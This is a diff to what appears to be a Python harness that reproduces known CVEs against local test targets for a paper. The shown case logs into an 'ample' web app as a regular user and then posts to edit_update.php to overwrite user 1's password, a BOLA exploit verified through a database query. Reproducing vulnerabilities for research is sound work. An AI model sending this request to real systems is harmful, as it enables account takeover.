@@ -145,15 +145,18 @@ def validate_46449(run_dir: Path) -> dict[str, object]:
     expected = hashlib.md5(marker.encode()).hexdigest()
     playwright, browser, context = browser_context()
     try:
-        login = context.request.post(
-            "http://localhost:8088/ample/app/action/login.php",
-            form={"username": "fuzzer@gmail.com", "password": "admin", "admin_login": "1"},
-        )
+        page = context.new_page()
+        page.goto("http://localhost:8088/ample", wait_until="domcontentloaded")
+        page.get_by_placeholder("Enter your username").fill("fuzzer@gmail.com")
+        page.get_by_placeholder("Enter your password").fill("admin")
+        page.get_by_placeholder("Enter your password").press("Enter")
+        page.wait_for_load_state("domcontentloaded")
+        profile = context.request.get("http://localhost:8088/ample/index.php?page=profile")
+        logged_in = profile.status == 200 and "fuzzer@gmail.com" in profile.text()
         mutation = context.request.post(
             "http://localhost:8088/ample/app/action/edit_update.php",
             form={"user_id": "1", "password": marker, "c_password": marker},
         )
-        login_text = login.text().strip()
         mutation_text = mutation.text().strip()
         mutation_status = mutation.status
         cookies = context.cookies()
@@ -162,7 +165,7 @@ def validate_46449(run_dir: Path) -> dict[str, object]:
         browser.close()
         playwright.stop()
     after = database_query(target, "SELECT password FROM user WHERE id=1")
-    result = login_text == "true" and mutation_text == "yes" and before != after == expected
+    result = logged_in and mutation_text == "yes" and before != after == expected
     return {
         "case": "CVE_2023_46449",
         "kind": "BOLA",
@@ -368,6 +371,7 @@ def restore_primary(active_target: str | None, run_dir: Path) -> dict[str, objec
 def main() -> int:
     parser = argparse.ArgumentParser()
     parser.add_argument("--output", type=Path)
+    parser.add_argument("--case", choices=[validator.__name__.removeprefix("validate_") for _, validator in CASES])
     args = parser.parse_args()
     timestamp = time.strftime("%Y%m%dT%H%M%SZ", time.gmtime())
     run_dir = RUN_ROOT / f"remaining-paper-validation-{timestamp}"
@@ -387,7 +391,12 @@ def main() -> int:
 
     stop_target("CVE_2025_0802")
     try:
-        for index, (target, validator) in enumerate(CASES, start=1):
+        selected_cases = [
+            (target, validator)
+            for target, validator in CASES
+            if args.case is None or validator.__name__.removeprefix("validate_") == args.case
+        ]
+        for index, (target, validator) in enumerate(selected_cases, start=1):
             case_name = validator.__name__.removeprefix("validate_")
             target_log = run_dir / f"{index:02d}-{case_name}-target.log"
             try:
@@ -421,7 +430,7 @@ def main() -> int:
     shutil.copy2(output, run_dir / "summary.json") if output != run_dir / "summary.json" else None
     run(["chmod", "-R", "g+rwX", str(run_dir)], check=False)
     print(json.dumps(summary, indent=2, sort_keys=True))
-    return 0 if summary["verified_count"] == len(CASES) else 2
+    return 0 if summary["verified_count"] == len(selected_cases) else 2
 
 
 if __name__ == "__main__":
